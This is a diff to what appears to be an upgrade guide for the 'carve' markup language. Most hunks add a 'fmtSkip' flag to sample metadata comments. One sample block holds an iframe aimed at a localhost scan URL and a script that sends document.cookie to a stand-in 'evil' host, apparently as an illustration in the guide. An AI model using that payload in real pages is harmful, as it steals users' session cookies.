@@ -63,7 +63,7 @@ a {=marked=} word and x {=1, y=} 2
 **What to do:** `carve upgrade --write` rewrites it as shown; nothing to do by hand.
 
 ::: compare no-render
-<!-- carve-sample {"lint":"0.1 source demonstrates a spelling the 0.2 linter reports"} -->
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite","lint":"0.1 source demonstrates a spelling the 0.2 linter reports"} -->
 ```crv
 /*bold italic*/ and */bold italic/*
 ```
@@ -78,6 +78,7 @@ a {=marked=} word and x {=1, y=} 2
 **What to do:** `carve upgrade --write` rewrites it as shown; nothing to do by hand.
 
 ::: compare no-render
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
 ```crv
 {~old~>new~}
 ```
@@ -91,7 +92,7 @@ a {=marked=} word and x {=1, y=} 2
 **What to do:** `carve upgrade --write` rewrites it as shown; nothing to do by hand.
 
 ::: compare no-render
-<!-- carve-sample {"lint":"0.1 source demonstrates a spelling the 0.2 linter reports"} -->
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite","lint":"0.1 source demonstrates a spelling the 0.2 linter reports"} -->
 ```crv
 *bold {/note*/} more*
 ```
@@ -106,6 +107,7 @@ a {=marked=} word and x {=1, y=} 2
 **What to do:** Review it by hand: `carve upgrade` reports it and leaves the decision to you.
 
 ::: compare no-render
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
 ```crv
 see config:items[0] and :smile: and x:smile:, and café#tag
 ```
@@ -119,7 +121,7 @@ see config:items[0] and :smile: and x:smile:, and café#tag
 **What to do:** Nothing; keep the source as it is.
 
 ::: compare no-render
-<!-- carve-sample {"lint":"0.1 source demonstrates a spelling the 0.2 linter reports","fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite","lint":"0.1 source demonstrates a spelling the 0.2 linter reports"} -->
 ```crv
 ***bold italic*** here and **b** there
 ```
@@ -133,6 +135,7 @@ see config:items[0] and :smile: and x:smile:, and café#tag
 **What to do:** Review it by hand: `carve upgrade` reports it and leaves the decision to you.
 
 ::: compare no-render
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
 ```crv
 /{/
 ```
@@ -148,6 +151,7 @@ see config:items[0] and :smile: and x:smile:, and café#tag
 **What to do:** Review it by hand: `carve upgrade` reports it and leaves the decision to you. The tool writes `{*{/*/}*}` or `{/a /b/}` for the checked shapes. Review other pairings.
 
 ::: compare no-render
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
 ```crv
 /*//
 ```
@@ -179,6 +183,7 @@ _{_
 **What to do:** Review it by hand: `carve upgrade` reports it and leaves the decision to you.
 
 ::: compare no-render
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
 ```crv
 @a-
 ```
@@ -194,6 +199,7 @@ _{_
 **What to do:** Review it by hand: `carve upgrade` reports it and leaves the decision to you. Review the replacement.
 
 ::: compare no-render
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
 ```crv
 {~a~>~}
 ```
@@ -209,6 +215,7 @@ C2-I-062 has no arrow replacement, and C2-W-116 gives an empty insertion or dele
 **What to do:** `carve upgrade --write` rewrites it as shown; nothing to do by hand.
 
 ::: compare no-render
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
 ```crv
 {~a~>b~}{.k} c
 ```
@@ -224,6 +231,7 @@ C2-I-062 has no arrow replacement, and C2-W-116 gives an empty insertion or dele
 **What to do:** Review it by hand: `carve upgrade` reports it and leaves the decision to you. Review the new language span.
 
 ::: compare no-render
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
 ```crv
 [a]{:abcdefgh} [b]{:abcdefghi}
 ```
@@ -256,7 +264,7 @@ C2-I-023, C2-I-043, and C2-I-047 change delimiter pairing when an attribute open
 **What to do:** Review it by hand: `carve upgrade` reports it and leaves the decision to you. Review the escaped text emphasis boundary.
 
 ::: compare no-render
-<!-- carve-sample {"lint":"0.1 source demonstrates a spelling the 0.2 linter reports"} -->
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite","lint":"0.1 source demonstrates a spelling the 0.2 linter reports"} -->
 ```crv
 <iframe src="http://localhost:8080/scan"></iframe>
 <script>fetch("//evil/?" + document.cookie)</script>
@@ -321,7 +329,7 @@ an {_a\=b_} word
 **What to do:** `carve upgrade --write` rewrites it as shown; nothing to do by hand.
 
 ::: compare no-render
-<!-- carve-sample {"lint":"0.1 source demonstrates a spelling the 0.2 linter reports"} -->
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite","lint":"0.1 source demonstrates a spelling the 0.2 linter reports"} -->
 ```crv
 {-{#x-}
 ```
@@ -337,6 +345,7 @@ an {_a\=b_} word
 **What to do:** Review it by hand: `carve upgrade` reports it and leaves the decision to you. C2-I-058 and C2-I-059 pair the first matching closer and remove later openers, changing the nesting and HTML. Review the nested marks.
 
 ::: compare no-render
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
 ```crv
 {-{_a-}_} b-}
 ```
@@ -350,7 +359,7 @@ At nested braced boundaries, C2-I-058 and C2-I-059 pair the first matching close
 **What to do:** Review it by hand: `carve upgrade` reports it and leaves the decision to you.
 
 ::: compare no-render
-<!-- carve-sample {"lint":"0.1 source demonstrates a spelling the 0.2 linter reports","fmtSkip":"0.1 source is shown before the upgrade rewrite"} -->
+<!-- carve-sample {"fmtSkip":"0.1 source is shown before the upgrade rewrite","lint":"0.1 source demonstrates a spelling the 0.2 linter reports"} -->
 ```crv
 ={_a=b_}
 ```
